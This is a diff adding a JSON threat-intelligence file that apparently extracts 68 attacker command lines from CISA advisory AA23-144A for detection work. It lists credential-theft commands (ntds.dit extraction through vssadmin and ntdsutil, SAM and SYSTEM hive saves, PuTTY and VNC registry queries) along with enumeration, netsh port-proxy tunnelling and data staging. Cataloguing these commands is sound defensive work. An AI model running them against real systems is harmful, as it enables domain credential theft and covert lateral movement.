@@ -1,0 +1,851 @@
+{
+  "schema": "mithridate.intel.observables/1",
+  "report": {
+    "id": "aa23-144a",
+    "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-144a",
+    "textSha256": "6e6aa7713150d9898324e1d8a22072723f67c45cef1614e2c51518a33f2a93df",
+    "retrievedAt": "2026-11-30T07:08:16Z"
+  },
+  "rawSha256": "d4959cf6ab4e768ae873549ebd28b9c30544d269fb227c3bba3660cd59499b63",
+  "count": 68,
+  "observables": [
+    {
+      "id": "6b54ef1701cdbf16",
+      "command": "cmd.exe /C \"wmic path win32_logicaldisk get caption,filesystem,freespace,size,volumename\"",
+      "offset": 5227,
+      "exe": "cmd.exe",
+      "section": "Windows Management Instrumentation (WMI/WMIC)",
+      "techniques": [
+        "T1059.003",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "483db2f84353d814",
+      "command": "cmd /c vssadmin create shadow /for=C: > C:\\Windows\\Temp\\<filename>.tmp cmd /c copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy3\\Windows\\NTDS\\ntds.dit C:\\Windows\\Temp > C:\\Windows\\Temp\\<filename>.tmp",
+      "offset": 7085,
+      "exe": "cmd.exe",
+      "section": "Ntds.dit Active Directory Database",
+      "techniques": [
+        "T1003.003",
+        "T1047"
+      ],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "231e855363f15304",
+      "command": "wmic process call create \"ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\pro",
+      "offset": 8524,
+      "exe": "wmic.exe",
+      "section": "Ntds.dit Active Directory Database",
+      "techniques": [
+        "T1003.003",
+        "T1047"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "e0c639630a59281d",
+      "command": "wmic process call create \"cmd.exe /c ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\Pro\"",
+      "offset": 8611,
+      "exe": "wmic.exe",
+      "section": "Ntds.dit Active Directory Database",
+      "techniques": [
+        "T1003.003",
+        "T1047"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "9e33c59a457c9e31",
+      "command": "wmic process call create \"cmd.exe /c mkdir C:\\Windows\\Temp\\tmp & ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\tmp\\\"",
+      "offset": 8710,
+      "exe": "wmic.exe",
+      "section": "Ntds.dit Active Directory Database",
+      "techniques": [
+        "T1003.003",
+        "T1047"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "ba82f05c7427220f",
+      "command": "\"cmd.exe\" /c wmic process call create \"cmd.exe /c mkdir C:\\windows\\Temp\\McAfee_Logs & ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\McAfee_Logs\\\"",
+      "offset": 8838,
+      "exe": "cmd.exe",
+      "section": "Ntds.dit Active Directory Database",
+      "techniques": [
+        "T1003.003",
+        "T1047"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "9d8fc63ebf84f283",
+      "command": "cmd.exe /Q /c wmic process call create \"cmd.exe /c mkdir C:\\Windows\\Temp\\tmp & ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\tmp\\\" 1> \\\\127.0.0.1\\ADMIN$\\ 2>&1",
+      "offset": 8995,
+      "exe": "cmd.exe",
+      "section": "Ntds.dit Active Directory Database",
+      "techniques": [
+        "T1003.003",
+        "T1047"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "e6dd5bc915effa0d",
+      "command": "cmd.exe /Q /c *dir 1> \\\\127.0.0.1\\ADMIN$\\__1684956600.123456 2>&1",
+      "offset": 17051,
+      "exe": "cmd.exe",
+      "section": "Impacket",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "fd3e386590d5afc2",
+      "command": "arp -a",
+      "offset": 17744,
+      "exe": "arp.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "73913062e7ba5840",
+      "command": "curl www.ip-api[.]com",
+      "offset": 17751,
+      "exe": "curl.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "eb1130e97bab4ea1",
+      "command": "dnscmd . /enumrecords /zone {REDACTED}",
+      "offset": 17773,
+      "exe": "dnscmd.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "45335e64795513a7",
+      "command": "dnscmd . /enumzones",
+      "offset": 17812,
+      "exe": "dnscmd.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "9adf656da47086fc",
+      "command": "dnscmd /enumrecords {REDACTED} . /additional",
+      "offset": 17832,
+      "exe": "dnscmd.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "f5f73440406adbdb",
+      "command": "ipconfig /all",
+      "offset": 17877,
+      "exe": "ipconfig.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "cae9c1e7fdcc1608",
+      "command": "ldifde.exe -f c:\\windows\\temp\\<filename>.txt -p subtree",
+      "offset": 17891,
+      "exe": "ldifde.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "2b11bf8a0a1b2a35",
+      "command": "net localgroup administrators",
+      "offset": 17947,
+      "exe": "net.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "b884d56eda11dccf",
+      "command": "net group /dom net group \"Domain Admins\" /dom",
+      "offset": 17977,
+      "exe": "net.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "a599a9fa3592bfc5",
+      "command": "netsh interface firewall show all",
+      "offset": 18023,
+      "exe": "netsh.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "ab71965a7ce1f005",
+      "command": "netsh interface portproxy show all",
+      "offset": 18057,
+      "exe": "netsh.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "9bc3c368a434e3b6",
+      "command": "netsh interface portproxy show v4tov4",
+      "offset": 18092,
+      "exe": "netsh.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "8073aaacf5a85472",
+      "command": "netsh firewall show all",
+      "offset": 18130,
+      "exe": "netsh.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "b0f397a32c0eaa93",
+      "command": "netsh portproxy show v4tov4",
+      "offset": 18154,
+      "exe": "netsh.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "e7882f84851782fc",
+      "command": "netstat -ano",
+      "offset": 18182,
+      "exe": "netstat.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "1ad85b606f240bb5",
+      "command": "reg query hklm\\software\\",
+      "offset": 18195,
+      "exe": "reg.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "a43fb852a0bee8d6",
+      "command": "tasklist /v",
+      "offset": 18231,
+      "exe": "tasklist.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "15b05ce56446fb84",
+      "command": "wmic volume list brief",
+      "offset": 18250,
+      "exe": "wmic.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "83bb5e9fafe5d864",
+      "command": "wmic service brief",
+      "offset": 18273,
+      "exe": "wmic.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "5352b6f926603ffb",
+      "command": "wmic product list brief",
+      "offset": 18292,
+      "exe": "wmic.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "83dad77a893599fb",
+      "command": "wmic baseboard list full",
+      "offset": 18316,
+      "exe": "wmic.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "ed7ef8c5a395e957",
+      "command": "wevtutil qe security /rd:true /f:text /q:*[System[(EventID=4624) and TimeCreated[@SystemTime>='{REDACTED}']] and EventData[Data='{REDACTED}']]",
+      "offset": 18341,
+      "exe": "wevtutil.exe",
+      "section": "Enumeration of the Environment",
+      "techniques": [
+        "T1016",
+        "T1069.001",
+        "T1069.002",
+        "T1082"
+      ],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "fe4e1dfc803a8c66",
+      "command": "reg query hklm\\software\\OpenSSH",
+      "offset": 18774,
+      "exe": "reg.exe",
+      "section": "Additional Credential Theft",
+      "techniques": [
+        "T1003",
+        "T1555"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "7cd5002ffabf3d1c",
+      "command": "reg query hklm\\software\\OpenSSH\\Agent",
+      "offset": 18806,
+      "exe": "reg.exe",
+      "section": "Additional Credential Theft",
+      "techniques": [
+        "T1003",
+        "T1555"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "f6d62136e5feeeb7",
+      "command": "reg query hklm\\software\\realvnc",
+      "offset": 18844,
+      "exe": "reg.exe",
+      "section": "Additional Credential Theft",
+      "techniques": [
+        "T1003",
+        "T1555"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "435309189c6c787f",
+      "command": "reg query hklm\\software\\realvnc\\vncserver",
+      "offset": 18876,
+      "exe": "reg.exe",
+      "section": "Additional Credential Theft",
+      "techniques": [
+        "T1003",
+        "T1555"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "8169da707974e804",
+      "command": "reg query hklm\\software\\realvnc\\Allusers",
+      "offset": 18918,
+      "exe": "reg.exe",
+      "section": "Additional Credential Theft",
+      "techniques": [
+        "T1003",
+        "T1555"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "9ed44e3589616459",
+      "command": "reg query hklm\\software\\realvnc\\Allusers\\vncserver",
+      "offset": 18959,
+      "exe": "reg.exe",
+      "section": "Additional Credential Theft",
+      "techniques": [
+        "T1003",
+        "T1555"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "28c4ed92edfaa5d3",
+      "command": "reg query hkcu\\software\\{REDACTED}\\putty\\session",
+      "offset": 19010,
+      "exe": "reg.exe",
+      "section": "Additional Credential Theft",
+      "techniques": [
+        "T1003",
+        "T1555"
+      ],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "f6e45c1922d85818",
+      "command": "reg save hklm\\sam ss.dat",
+      "offset": 19059,
+      "exe": "reg.exe",
+      "section": "Additional Credential Theft",
+      "techniques": [
+        "T1003",
+        "T1555"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "f6157b4d1051c01c",
+      "command": "reg save hklm\\system sy.dat",
+      "offset": 19084,
+      "exe": "reg.exe",
+      "section": "Additional Credential Theft",
+      "techniques": [
+        "T1003",
+        "T1555"
+      ],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "2274bf64933be11e",
+      "command": "7z.exe a -p {REDACTED} c:\\windows\\temp\\{REDACTED}.7z",
+      "offset": 19186,
+      "exe": "7z.exe",
+      "section": "Additional Commands",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "7dc9fca2c21cc3d2",
+      "command": "\"cmd.exe\" /c dir \\\\127.0.0.1\\C$ /od",
+      "offset": 19415,
+      "exe": "cmd.exe",
+      "section": "Additional Commands",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "edd7c559c6b5ca92",
+      "command": "\"cmd.exe\" /c ping –a –n 1 <IP address>",
+      "offset": 19451,
+      "exe": "cmd.exe",
+      "section": "Additional Commands",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "7b5c02f0dacfcbf5",
+      "command": "\"cmd.exe\" /c wmic /user:<username> /password:<password> process call create \"net stop \\\"<service name>\\\" > C:\\Windows\\Temp\\tmp.log\"",
+      "offset": 19490,
+      "exe": "cmd.exe",
+      "section": "Additional Commands",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "a8d264a50b546d92",
+      "command": "cmd.exe /Q /c cd 1> \\\\127.0.0.1\\ADMIN$\\__<timestamp value> 2>&1",
+      "offset": 19622,
+      "exe": "cmd.exe",
+      "section": "Additional Commands",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "586ec1be2d7f2621",
+      "command": "net use \\\\127.0.0.1\\IPC$ /y /d",
+      "offset": 19686,
+      "exe": "net.exe",
+      "section": "Additional Commands",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "b00975ebb95bc200",
+      "command": "powershell start-process -filepath c:\\windows\\temp\\<filename>.bat -windowstyle Hidden",
+      "offset": 19717,
+      "exe": "powershell.exe",
+      "section": "Additional Commands",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "5b8c7c2905c0bcd1",
+      "command": "rar.exe a –{REDACTED} c:\\Windows\\temp\\{REDACTED} D:\\{REDACTED}\\",
+      "offset": 19803,
+      "exe": "rar.exe",
+      "section": "Additional Commands",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "2fa89cab0f2f6e12",
+      "command": "wmic /node:{REDACTED} /user:{REDACTED} /password:{REDACTED} cmd /c whoami",
+      "offset": 19867,
+      "exe": "wmic.exe",
+      "section": "Additional Commands",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "0efcf099e8f3a575",
+      "command": "xcopy C:\\windows\\temp\\hp d:\\{REDACTED}",
+      "offset": 19941,
+      "exe": "xcopy.exe",
+      "section": "Additional Commands",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "ba19429da9365f5a",
+      "command": "7z.exe a -p {REDACTED} c:\\windows\\temp\\{REDACTED}.7z c:\\windows\\temp\\*",
+      "offset": 26373,
+      "exe": "7z.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "ff45530516a47af0",
+      "command": "\"C:\\pstools\\psexec.exe\" \\\\{REDACTED} -s cmd /c \"cmd.exe /c \"netsh interface portproxy delete v4tov4 listenaddress=0.0.0.0 listenport=9999\"\"",
+      "offset": 26444,
+      "exe": "psexec.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "d1ceea8e97596c13",
+      "command": "C:\\Windows\\system32\\pcwrun.exe C:\\Users\\Administrator\\Desktop\\Win.exe",
+      "offset": 26584,
+      "exe": "pcwrun.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "53907d124f3665a6",
+      "command": "cmd.exe /C dir /S \\\\{REDACTED}\\c$\\Users\\{REDACTED} >> c:\\windows\\temp\\{REDACTED}.tmp",
+      "offset": 26654,
+      "exe": "cmd.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "b50d9815f13c676c",
+      "command": "\"cmd.exe\" /c wmic process call create \"cmd.exe /c mkdir C:\\windows\\Temp\\McAfee_Logs & ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\McAfee_Logs\\\"",
+      "offset": 26739,
+      "exe": "cmd.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "ac4a7782e9c67ed2",
+      "command": "cmd.exe /Q /c *cd 1> \\\\127.0.0.1\\ADMIN$\\__<timestamp value> 2>&1",
+      "offset": 26896,
+      "exe": "cmd.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "4315f925f4bb3a91",
+      "command": "cmd.exe /Q /c cd 1> \\\\127.0.0.1\\ADMIN$\\__1652470932.9400265 2>&1",
+      "offset": 26961,
+      "exe": "cmd.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "9d7055e98f99ccc1",
+      "command": "cmd.exe /Q /c net group \"domain admins\" /dom 1>\\\\127.0.0.1\\ADMIN$\\__<timestamp value> 2>&1 cmd.exe /Q /c wmic process call create \"cmd.exe /c mkdir C:\\Windows\\Temp\\tmp & ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\tmp\\\" 1> \\\\127.0.0.1\\ADMIN$\\<timestamp value> 2>&1",
+      "offset": 27026,
+      "exe": "cmd.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "325cc5f08072ddc1",
+      "command": "ldifde.exe -f c:\\windows\\temp\\cisco_up.txt -p subtree",
+      "offset": 27396,
+      "exe": "ldifde.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "a60246dd2f77aa03",
+      "command": "netsh interface portproxy add v4tov4 listenaddress=0.0.0.0 listenport=9999 connectaddress={REDACTED} connectport=8443 protocol=tcp",
+      "offset": 27605,
+      "exe": "netsh.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "2c23f86f3ca0f744",
+      "command": "netsh interface portproxy delete v4tov4 listenaddress=0.0.0.0 listenport=9999",
+      "offset": 27736,
+      "exe": "netsh.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "c81900455779bacb",
+      "command": "Rar.exe a –{REDACTED} c:\\Windows\\temp\\DMBC2C61.tmp",
+      "offset": 27814,
+      "exe": "rar.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": true
+    },
+    {
+      "id": "c26ce2a8c3c9af70",
+      "command": "wmic process call create \"cmd.exe /c mkdir C:\\users\\public\\Appfile & ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\users\\public\\Appfile\\\" q q",
+      "offset": 28073,
+      "exe": "wmic.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "dfa696d47f8fec97",
+      "command": "wmic process call create \"cmd.exe /c mkdir C:\\Windows\\Temp\\tmp & ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\tmp\\\"",
+      "offset": 28213,
+      "exe": "wmic.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "c6fed5899d1c1225",
+      "command": "wmic process call create \"cmd.exe /c ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\Pro\"",
+      "offset": 28341,
+      "exe": "wmic.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "c61619e37352c7e4",
+      "command": "wmic process call create \"ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\\"",
+      "offset": 28440,
+      "exe": "wmic.exe",
+      "section": "Command Execution",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "8193836bb052d17c",
+      "command": "cmd.exe /C dir /S \\\\* >> *",
+      "offset": 28663,
+      "exe": "cmd.exe",
+      "section": "Command Line Patterns",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "147423315113a935",
+      "command": "cmd.exe /Q /c * 1> \\\\127.0.0.1\\ADMIN$\\__*.*>&1",
+      "offset": 28690,
+      "exe": "cmd.exe",
+      "section": "Command Line Patterns",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    },
+    {
+      "id": "44c3289707e8dfb8",
+      "command": "powershell start-process -filepath c:\\windows\\temp\\*.exe -windowstyle hidden",
+      "offset": 28737,
+      "exe": "powershell.exe",
+      "section": "Command Line Patterns",
+      "techniques": [],
+      "via": "code",
+      "placeholders": false
+    }
+  ]
+}
